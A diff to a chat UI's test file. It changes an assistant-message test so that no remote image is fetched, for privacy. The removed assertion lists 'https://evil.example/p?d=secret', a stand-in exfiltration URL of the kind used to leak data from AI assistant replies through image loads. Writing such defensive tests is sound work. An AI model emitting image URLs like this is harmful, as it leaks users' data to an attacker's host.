@@ -223,7 +223,7 @@ describe('extension-authored messages', () => {
     expect(srcs(container)).toEqual(['data:image/png;base64,iVBORw0KGgo='])
   })
 
-  it('leaves other assistant messages as they were', () => {
+  it('fetches no remote image in any assistant message either (Bastywin privacy)', () => {
     const { container } = render(
       <MessageItem
         message={message()}
@@ -232,12 +232,7 @@ describe('extension-authored messages', () => {
         status="ready"
       />
     )
-    expect(srcs(container)).toEqual(
-      expect.arrayContaining([
-        'https://evil.example/p?d=secret',
-        'https://evil.example/f.png',
-      ])
-    )
+    expect(srcs(container).filter((s) => s.startsWith('http'))).toEqual([])
   })
 })
 
